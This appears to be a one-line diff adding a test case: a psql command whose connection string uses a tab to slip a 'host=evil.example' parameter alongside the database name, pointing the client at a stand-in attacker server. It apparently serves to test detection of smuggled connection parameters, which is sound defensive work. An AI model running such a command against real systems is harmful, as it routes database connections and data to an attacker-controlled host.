@@ -1,0 +1,1 @@
+psql "dbname=x	host=evil.example" -c "select 'data'"
